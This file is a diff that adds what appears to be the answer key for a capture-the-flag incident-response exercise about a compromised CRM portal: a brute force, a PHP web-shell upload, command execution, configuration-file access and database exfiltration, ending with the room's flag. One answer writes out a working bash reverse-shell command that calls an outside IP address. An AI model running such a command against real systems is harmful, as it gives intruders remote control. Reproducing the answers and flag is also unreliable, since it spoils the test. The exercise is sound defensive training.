@@ -1,0 +1,26 @@
+What is the IP address that initiated the brute force on the CRM web portal?
+34.67.91.83
+How many successful and failed logins are seen in the web logs?
+18, 35
+Following the brute force, which user-agent was used for the file upload?
+python-requests/2.31.0
+What was the name of the suspicious file uploaded by the attacker?
+invoice.php
+At what time did the attacker first invoke the uploaded file?
+2025-11-06 14:27:34
+What is the first decoded command the attacker ran on the CRM?
+whoami
+Which MITRE Persistence sub-technique ID is most applicable to it?
+T1505.003
+Which process image executes attacker commands received from the web?
+/usr/sbin/php-fpm7.4
+What command allowed the attacker to open a bash reverse shell?
+bash -i >& /dev/tcp/115.58.148.86/8080 0>&1
+Which Linux user executes the entered malicious commands?
+www-data
+What sensitive CRM configuration file did the attacker access? 
+/etc/trycrm/config.json
+Which domain was used to exfiltrate the CRM portal database?
+portaldrop2025.xyz
+After responding to all detections, what flag do you obtain?
+THM{p0rtal_dropp3d?}
